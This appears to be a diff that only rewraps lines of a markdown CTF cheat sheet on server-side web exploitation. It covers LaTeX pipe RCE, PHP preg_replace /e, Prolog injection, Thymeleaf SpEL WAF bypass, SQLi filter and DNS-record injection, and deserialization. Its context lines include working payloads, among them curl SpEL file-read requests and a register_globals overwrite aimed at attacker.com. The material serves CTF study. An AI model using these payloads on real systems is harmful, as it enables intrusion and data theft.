@@ -9,7 +9,8 @@
 - [Perl open() RCE](#perl-open-rce)
 - [LaTeX Injection RCE (Hack.lu CTF 2012)](#latex-injection-rce-hacklu-ctf-2012)
 - [Server-Side JS eval Blocklist Bypass](#server-side-js-eval-blocklist-bypass)
-- [PHP preg_replace /e Modifier RCE (PlaidCTF 2014)](#php-preg_replace-e-modifier-rce-plaidctf-2014)
+- [PHP preg_replace /e Modifier RCE (PlaidCTF
+  2014)](#php-preg_replace-e-modifier-rce-plaidctf-2014)
 - [Prolog Injection (PoliCTF 2015)](#prolog-injection-polictf-2015)
 - [ReDoS as Timing Oracle](#redos-as-timing-oracle)
 - [File Upload to RCE Techniques](#file-upload-to-rce-techniques)
@@ -19,21 +20,36 @@
   - [Gogs Symlink RCE (CVE-2025-8110)](#gogs-symlink-rce-cve-2025-8110)
   - [ZipSlip + SQLi](#zipslip--sqli)
 - [PHP Deserialization from Cookies](#php-deserialization-from-cookies)
-- [PHP extract() / register_globals Variable Overwrite (SecuInside 2013)](#php-extract--register_globals-variable-overwrite-secuinside-2013)
+- [PHP extract() / register_globals Variable Overwrite (SecuInside
+  2013)](#php-extract--register_globals-variable-overwrite-secuinside-2013)
 - [XPath Blind Injection (BaltCTF 2013)](#xpath-blind-injection-baltctf-2013)
 - [API Filter/Query Parameter Injection](#api-filterquery-parameter-injection)
 - [HTTP Response Header Data Hiding](#http-response-header-data-hiding)
 - [WebSocket Mass Assignment](#websocket-mass-assignment)
-- [Thymeleaf SpEL SSTI + Spring FileCopyUtils WAF Bypass (ApoorvCTF 2026)](#thymeleaf-spel-ssti--spring-filecopyutils-waf-bypass-apoorvctf-2026)
-- [SQLi Keyword Fragmentation Bypass (SecuInside 2013)](#sqli-keyword-fragmentation-bypass-secuinside-2013)
-- [SQL WHERE Bypass via ORDER BY CASE (Sharif CTF 2016)](#sql-where-bypass-via-order-by-case-sharif-ctf-2016)
-- [SQL Injection via DNS Records (PlaidCTF 2014)](#sql-injection-via-dns-records-plaidctf-2014)
-- [Pickle Chaining via STOP Opcode Stripping (VolgaCTF 2013)](#pickle-chaining-via-stop-opcode-stripping-volgactf-2013) *(stub — see [server-side-deser.md](server-side-deser.md))*
-- [Java Deserialization (ysoserial)](#java-deserialization-ysoserial) *(stub — see [server-side-deser.md](server-side-deser.md))*
-- [Python Pickle Deserialization](#python-pickle-deserialization) *(stub — see [server-side-deser.md](server-side-deser.md))*
-- [Race Conditions (TOCTOU)](#race-conditions-toctou) *(stub — see [server-side-deser.md](server-side-deser.md))*
+- [Thymeleaf SpEL SSTI + Spring FileCopyUtils WAF Bypass (ApoorvCTF
+  2026)](#thymeleaf-spel-ssti--spring-filecopyutils-waf-bypass-apoorvctf-2026)
+- [SQLi Keyword Fragmentation Bypass (SecuInside
+  2013)](#sqli-keyword-fragmentation-bypass-secuinside-2013)
+- [SQL WHERE Bypass via ORDER BY CASE (Sharif CTF
+  2016)](#sql-where-bypass-via-order-by-case-sharif-ctf-2016)
+- [SQL Injection via DNS Records (PlaidCTF
+  2014)](#sql-injection-via-dns-records-plaidctf-2014)
+- [Pickle Chaining via STOP Opcode Stripping (VolgaCTF
+  2013)](#pickle-chaining-via-stop-opcode-stripping-volgactf-2013) *(stub — see
+  [server-side-deser.md](server-side-deser.md))*
+- [Java Deserialization (ysoserial)](#java-deserialization-ysoserial) *(stub —
+  see [server-side-deser.md](server-side-deser.md))*
+- [Python Pickle Deserialization](#python-pickle-deserialization) *(stub — see
+  [server-side-deser.md](server-side-deser.md))*
+- [Race Conditions (TOCTOU)](#race-conditions-toctou) *(stub — see
+  [server-side-deser.md](server-side-deser.md))*
 
-For injection attacks (SQLi, SSTI, SSRF, XXE, command injection, PHP type juggling, PHP file inclusion), see [server-side.md](server-side.md). For deserialization attacks (Java, Pickle) and race conditions, see [server-side-deser.md](server-side-deser.md). For CVE-specific exploits, path traversal bypasses, Flask/Werkzeug debug, and other advanced techniques, see [server-side-advanced.md](server-side-advanced.md).
+For injection attacks (SQLi, SSTI, SSRF, XXE, command injection, PHP type
+juggling, PHP file inclusion), see [server-side.md](server-side.md). For
+deserialization attacks (Java, Pickle) and race conditions, see
+[server-side-deser.md](server-side-deser.md). For CVE-specific exploits, path
+traversal bypasses, Flask/Werkzeug debug, and other advanced techniques, see
+[server-side-advanced.md](server-side-advanced.md).
 
 ---
 
@@ -78,7 +94,9 @@ open(my $fh, $user_controlled_path);  # 2-arg open interprets mode chars
 
 ## LaTeX Injection RCE (Hack.lu CTF 2012)
 
-**Pattern:** Web applications that compile user-supplied LaTeX (PDF generation services, scientific paper renderers) allow command execution via `\input` with pipe syntax.
+**Pattern:** Web applications that compile user-supplied LaTeX (PDF generation
+services, scientific paper renderers) allow command execution via `\input` with
+pipe syntax.
 
 **Read files:**
 
@@ -107,9 +125,13 @@ open(my $fh, $user_controlled_path);  # 2-arg open interprets mode chars
 \end{document}
 ```
 
-**Key insight:** LaTeX's `\input{|"cmd"}` syntax pipes shell command output directly into the document. The `\@@input` internal macro reads files without shell invocation. Use `\catcode` adjustments to handle special characters (underscores, braces) in command output.
+**Key insight:** LaTeX's `\input{|"cmd"}` syntax pipes shell command output
+directly into the document. The `\@@input` internal macro reads files without
+shell invocation. Use `\catcode` adjustments to handle special characters
+(underscores, braces) in command output.
 
-**Detection:** Any endpoint accepting `.tex` input, PDF preview/compile services, or "render LaTeX" functionality.
+**Detection:** Any endpoint accepting `.tex` input, PDF preview/compile
+services, or "render LaTeX" functionality.
 
 ---
 
@@ -126,7 +148,10 @@ row['con'+'structor']['con'+'structor']('return this')()
 
 ## PHP preg_replace /e Modifier RCE (PlaidCTF 2014)
 
-**Pattern:** PHP's `preg_replace()` with the `/e` modifier evaluates the replacement string as PHP code. Combined with `unserialize()` on user-controlled input, craft a serialized object whose properties trigger a code path using `preg_replace("/pattern/e", "system('cmd')", ...)`.
+**Pattern:** PHP's `preg_replace()` with the `/e` modifier evaluates the
+replacement string as PHP code. Combined with `unserialize()` on user-controlled
+input, craft a serialized object whose properties trigger a code path using
+`preg_replace("/pattern/e", "system('cmd')", ...)`.
 
 ```php
 // Vulnerable code pattern:
@@ -144,13 +169,18 @@ $cookie = serialize($filter);
 // Send as cookie → unserialize triggers preg_replace with /e
 ```
 
-**Key insight:** The `/e` modifier (deprecated in PHP 5.5, removed in PHP 7.0) turns `preg_replace` into an eval sink. In CTFs targeting PHP 5.x, check for `/e` in regex patterns. Combined with `unserialize()`, this enables RCE through POP gadget chains that set both pattern and replacement.
+**Key insight:** The `/e` modifier (deprecated in PHP 5.5, removed in PHP 7.0)
+turns `preg_replace` into an eval sink. In CTFs targeting PHP 5.x, check for
+`/e` in regex patterns. Combined with `unserialize()`, this enables RCE through
+POP gadget chains that set both pattern and replacement.
 
 ---
 
 ## Prolog Injection (PoliCTF 2015)
 
-**Pattern:** Service passes user input directly into a Prolog predicate call. Close the original predicate and inject additional Prolog goals for command execution.
+**Pattern:** Service passes user input directly into a Prolog predicate call.
+Close the original predicate and inject additional Prolog goals for command
+execution.
 
 ```text
 # Original query: hanoi(USER_INPUT)
@@ -159,15 +189,21 @@ $cookie = serialize($filter);
 3), exec(cat('/flag')), write('\n'
 ```
 
-**Identification:** Error messages containing "Prolog initialisation failed" or "Operator expected" reveal the backend. SWI-Prolog's `exec/1` and `shell/1` execute system commands.
+**Identification:** Error messages containing "Prolog initialisation failed" or
+"Operator expected" reveal the backend. SWI-Prolog's `exec/1` and `shell/1`
+execute system commands.
 
-**Key insight:** Prolog goals are chained with `,` (AND). Injecting `3), exec(cmd)` closes the original predicate and appends arbitrary Prolog goals. Similar to SQL injection but for logic programming backends. Also check for `process_create/3` and `read_file_to_string/3` as alternatives to `exec`.
+**Key insight:** Prolog goals are chained with `,` (AND). Injecting `3),
+exec(cmd)` closes the original predicate and appends arbitrary Prolog goals.
+Similar to SQL injection but for logic programming backends. Also check for
+`process_create/3` and `read_file_to_string/3` as alternatives to `exec`.
 
 ---
 
 ## ReDoS as Timing Oracle
 
-**Pattern (0xClinic):** Match user-supplied regex against file contents. Craft exponential-backtracking regexes that trigger only when a character matches.
+**Pattern (0xClinic):** Match user-supplied regex against file contents. Craft
+exponential-backtracking regexes that trigger only when a character matches.
 
 ```python
 def leak_char(known_prefix, position):
@@ -179,7 +215,8 @@ def leak_char(known_prefix, position):
             return c
 ```
 
-**Combine with path traversal** to target `/proc/1/environ` (secrets), `/proc/self/cmdline`.
+**Combine with path traversal** to target `/proc/1/environ` (secrets),
+`/proc/self/cmdline`.
 
 ---
 
@@ -198,11 +235,14 @@ def leak_char(known_prefix, position):
 
 ### Python .so Hijacking (by Siunam)
 
-1. Compile: `gcc -shared -fPIC -o auth.so malicious.c` with `__attribute__((constructor))`
+1. Compile: `gcc -shared -fPIC -o auth.so malicious.c` with
+   `__attribute__((constructor))`
 2. Upload via path traversal: `{"filename": "../utils/auth.so"}`
-3. Delete .pyc to force reimport: `{"filename": "../utils/__pycache__/auth.cpython-311.pyc"}`
+3. Delete .pyc to force reimport: `{"filename":
+   "../utils/__pycache__/auth.cpython-311.pyc"}`
 
-Reference: <https://siunam321.github.io/research/python-dirty-arbitrary-file-write-to-rce-via-writing-shared-object-files-or-overwriting-bytecode-files/>
+Reference:
+<https://siunam321.github.io/research/python-dirty-arbitrary-file-write-to-rce-via-writing-shared-object-files-or-overwriting-bytecode-files/>
 
 ### Gogs Symlink RCE (CVE-2025-8110)
 
@@ -228,7 +268,9 @@ Replace cookie with base64-encoded malicious serialized data.
 
 ## PHP extract() / register_globals Variable Overwrite (SecuInside 2013)
 
-**Pattern:** `extract($_GET)` or `extract($_POST)` overwrites internal PHP variables with user-supplied values, enabling database credential injection, path manipulation, or authentication bypass.
+**Pattern:** `extract($_GET)` or `extract($_POST)` overwrites internal PHP
+variables with user-supplied values, enabling database credential injection,
+path manipulation, or authentication bypass.
 
 ```php
 // Vulnerable pattern
@@ -240,15 +282,20 @@ if (!ini_get("register_globals")) extract($_GET);
 GET /?_BHVAR[db][host]=attacker.com&_BHVAR[db][user]=root&_BHVAR[db][pass]=pass
 ```
 
-**Key insight:** `extract()` imports array keys as local variables. Overwrite database connection parameters to point to an attacker-controlled MySQL server, then return crafted query results (file paths, credentials, etc.).
+**Key insight:** `extract()` imports array keys as local variables. Overwrite
+database connection parameters to point to an attacker-controlled MySQL server,
+then return crafted query results (file paths, credentials, etc.).
 
-**Detection:** Search source for `extract($_GET)`, `extract($_POST)`, `extract($_REQUEST)`. PHP `register_globals` (removed in 5.4) had the same effect globally.
+**Detection:** Search source for `extract($_GET)`, `extract($_POST)`,
+`extract($_REQUEST)`. PHP `register_globals` (removed in 5.4) had the same
+effect globally.
 
 ---
 
 ## XPath Blind Injection (BaltCTF 2013)
 
-**Pattern:** XPath queries constructed from user input enable blind data extraction via boolean-based or content-length oracles.
+**Pattern:** XPath queries constructed from user input enable blind data
+extraction via boolean-based or content-length oracles.
 
 ```text
 -- Injection in sort/filter parameter:
@@ -263,13 +310,17 @@ for pos in range(1, 100):
             result += c; break
 ```
 
-**Key insight:** XPath injection is similar to SQL injection but targets XML data stores. `normalize-space()` strips whitespace, `../../../` traverses the XML tree. Boolean oracle via response size differences (true queries return more results).
+**Key insight:** XPath injection is similar to SQL injection but targets XML
+data stores. `normalize-space()` strips whitespace, `../../../` traverses the
+XML tree. Boolean oracle via response size differences (true queries return more
+results).
 
 ---
 
 ## API Filter/Query Parameter Injection
 
-**Pattern (Poacher Supply Chain):** API accepts JSON filter. Adding extra fields exposes internal data.
+**Pattern (Poacher Supply Chain):** API accepts JSON filter. Adding extra fields
+exposes internal data.
 
 ```bash
 # UI sends: filter={"region":"all"}
@@ -302,13 +353,17 @@ Handler doesn't filter fields → privilege escalation.
 
 ## Thymeleaf SpEL SSTI + Spring FileCopyUtils WAF Bypass (ApoorvCTF 2026)
 
-**Pattern (Sugar Heist):** Spring Boot app with Thymeleaf template preview endpoint. WAF blocks standard file I/O classes (`Runtime`, `ProcessBuilder`, `FileInputStream`) but not Spring framework utilities.
+**Pattern (Sugar Heist):** Spring Boot app with Thymeleaf template preview
+endpoint. WAF blocks standard file I/O classes (`Runtime`, `ProcessBuilder`,
+`FileInputStream`) but not Spring framework utilities.
 
 **Attack chain:**
 
-1. **Mass assignment** to gain admin role (add `"role": "ADMIN"` to registration JSON)
+1. **Mass assignment** to gain admin role (add `"role": "ADMIN"` to registration
+   JSON)
 2. **SpEL injection** via template preview endpoint
-3. **WAF bypass** using `org.springframework.util.FileCopyUtils` instead of blocked classes
+3. **WAF bypass** using `org.springframework.util.FileCopyUtils` instead of
+   blocked classes
 
 ```bash
 # Step 1: Register as admin via mass assignment
@@ -329,7 +384,10 @@ curl -X POST http://target/api/admin/preview \
   -d '{"template": "${new java.lang.String(T(org.springframework.util.FileCopyUtils).copyToByteArray(new java.io.File(\"/app/fl\"+\"ag.txt\")))}"}'
 ```
 
-**Key insight:** Distroless containers have no shell (`/bin/sh`), making `Runtime.exec()` useless even without WAF. Spring's `FileCopyUtils.copyToByteArray()` reads files without spawning processes. String concatenation (`"fl"+"ag.txt"`) bypasses static keyword matching in WAFs.
+**Key insight:** Distroless containers have no shell (`/bin/sh`), making
+`Runtime.exec()` useless even without WAF. Spring's
+`FileCopyUtils.copyToByteArray()` reads files without spawning processes. String
+concatenation (`"fl"+"ag.txt"`) bypasses static keyword matching in WAFs.
 
 **Alternative SpEL file read payloads:**
 
@@ -338,15 +396,20 @@ ${T(org.springframework.util.StreamUtils).copyToString(new java.io.FileInputStre
 ${new String(T(java.nio.file.Files).readAllBytes(T(java.nio.file.Paths).get("/flag.txt")))}
 ```
 
-**Detection:** Spring Boot with `/api/admin/preview` or similar template rendering endpoint. Thymeleaf error messages in responses. `X-Api-Token` header pattern.
+**Detection:** Spring Boot with `/api/admin/preview` or similar template
+rendering endpoint. Thymeleaf error messages in responses. `X-Api-Token` header
+pattern.
 
 ---
 
 ## SQLi Keyword Fragmentation Bypass (SecuInside 2013)
 
-**Pattern:** Single-pass `preg_replace()` keyword filters can be bypassed by nesting the stripped keyword inside the payload word.
+**Pattern:** Single-pass `preg_replace()` keyword filters can be bypassed by
+nesting the stripped keyword inside the payload word.
 
-**Key insight:** If the filter strips `load_file` in a single pass, `unload_fileon` becomes `union` after removal. The inner keyword acts as a sacrificial fragment.
+**Key insight:** If the filter strips `load_file` in a single pass,
+`unload_fileon` becomes `union` after removal. The inner keyword acts as a
+sacrificial fragment.
 
 ```php
 // Vulnerable filter (single-pass, case-sensitive)
@@ -363,25 +426,32 @@ $str = preg_replace("/ /", "", $str);
 unload_fileon/**/selectload_filect/**/flag/**/frload_fileom/**/secrets
 ```
 
-**Variations:** Case-sensitive filters: mix case (`unIoN`). Space filters: `/**/`, `%09`, `%0a`. Recursive filters: double the keyword (`ununionion`). Always test whether the filter is single-pass or recursive.
+**Variations:** Case-sensitive filters: mix case (`unIoN`). Space filters:
+`/**/`, `%09`, `%0a`. Recursive filters: double the keyword (`ununionion`).
+Always test whether the filter is single-pass or recursive.
 
 ---
 
 ## SQL WHERE Bypass via ORDER BY CASE (Sharif CTF 2016)
 
-When `WHERE` clause restrictions prevent direct filtering, use `ORDER BY CASE` to control result ordering and extract data:
+When `WHERE` clause restrictions prevent direct filtering, use `ORDER BY CASE`
+to control result ordering and extract data:
 
 ```sql
 SELECT * FROM messages ORDER BY (CASE WHEN msg LIKE '%flag%' THEN 1 ELSE 0 END) DESC
 ```
 
-**Key insight:** Even without WHERE access, ORDER BY with conditional expressions forces target rows to appear first in results. Combine with `LIMIT 1` to isolate specific records.
+**Key insight:** Even without WHERE access, ORDER BY with conditional
+expressions forces target rows to appear first in results. Combine with `LIMIT
+1` to isolate specific records.
 
 ---
 
 ## SQL Injection via DNS Records (PlaidCTF 2014)
 
-**Pattern:** Application calls `gethostbyaddr()` or `dns_get_record()` on user-controlled IP addresses and uses the result in SQL queries without escaping. Inject SQL through DNS PTR or TXT records you control.
+**Pattern:** Application calls `gethostbyaddr()` or `dns_get_record()` on
+user-controlled IP addresses and uses the result in SQL queries without
+escaping. Inject SQL through DNS PTR or TXT records you control.
 
 **Attack setup:**
 
@@ -397,32 +467,50 @@ mysql_query("UPDATE users SET resetinfo='$details' WHERE ...");
 // TXT record: "' UNION SELECT flag FROM flags-- "
 ```
 
-**Key insight:** DNS records (PTR, TXT, MX) are an overlooked injection channel. Any application that resolves IPs/hostnames and incorporates the result into database queries is vulnerable. Control comes from setting up DNS records for attacker-owned domains or IP reverse DNS.
+**Key insight:** DNS records (PTR, TXT, MX) are an overlooked injection channel.
+Any application that resolves IPs/hostnames and incorporates the result into
+database queries is vulnerable. Control comes from setting up DNS records for
+attacker-owned domains or IP reverse DNS.
 
 ---
 
 ## Pickle Chaining via STOP Opcode Stripping (VolgaCTF 2013)
 
-Strip pickle STOP opcode (`\x2e`) from first payload, concatenate second — both `__reduce__` calls execute in single `pickle.loads()`. Chain `os.dup2()` for socket output. See [server-side-deser.md](server-side-deser.md#pickle-chaining-via-stop-opcode-stripping-volgactf-2013) for full exploit code.
+Strip pickle STOP opcode (`\x2e`) from first payload, concatenate second — both
+`__reduce__` calls execute in single `pickle.loads()`. Chain `os.dup2()` for
+socket output. See
+[server-side-deser.md](server-side-deser.md#pickle-chaining-via-stop-opcode-stripping-volgactf-2013)
+for full exploit code.
 
 ---
 
 ## Java Deserialization (ysoserial)
 
-Serialized Java objects in cookies/POST (starts with `rO0AB` / `aced0005`). Use ysoserial gadget chains (CommonsCollections, URLDNS for blind detection). See [server-side-deser.md](server-side-deser.md#java-deserialization-ysoserial) for payloads and bypass techniques.
+Serialized Java objects in cookies/POST (starts with `rO0AB` / `aced0005`). Use
+ysoserial gadget chains (CommonsCollections, URLDNS for blind detection). See
+[server-side-deser.md](server-side-deser.md#java-deserialization-ysoserial) for
+payloads and bypass techniques.
 
 ---
 
 ## Python Pickle Deserialization
 
-`pickle.loads()` calls `__reduce__()` for instant RCE via `(os.system, ('cmd',))`. Common in Flask sessions, ML model files, Redis objects. See [server-side-deser.md](server-side-deser.md#python-pickle-deserialization) for payloads and restricted unpickler bypasses.
+`pickle.loads()` calls `__reduce__()` for instant RCE via `(os.system,
+('cmd',))`. Common in Flask sessions, ML model files, Redis objects. See
+[server-side-deser.md](server-side-deser.md#python-pickle-deserialization) for
+payloads and restricted unpickler bypasses.
 
 ---
 
 ## Race Conditions (TOCTOU)
 
-Concurrent requests bypass check-then-act patterns (balance, coupons, registration uniqueness). Send 50+ simultaneous requests so all see pre-modification state. See [server-side-deser.md](server-side-deser.md#race-conditions-toctou) for async exploit code and detection patterns.
+Concurrent requests bypass check-then-act patterns (balance, coupons,
+registration uniqueness). Send 50+ simultaneous requests so all see
+pre-modification state. See
+[server-side-deser.md](server-side-deser.md#race-conditions-toctou) for async
+exploit code and detection patterns.
 
 ---
 
-*See also: [server-side.md](server-side.md) for core injection attacks (SQLi, SSTI, SSRF, XXE, command injection, PHP type juggling, PHP file inclusion).*
+*See also: [server-side.md](server-side.md) for core injection attacks (SQLi,
+SSTI, SSRF, XXE, command injection, PHP type juggling, PHP file inclusion).*
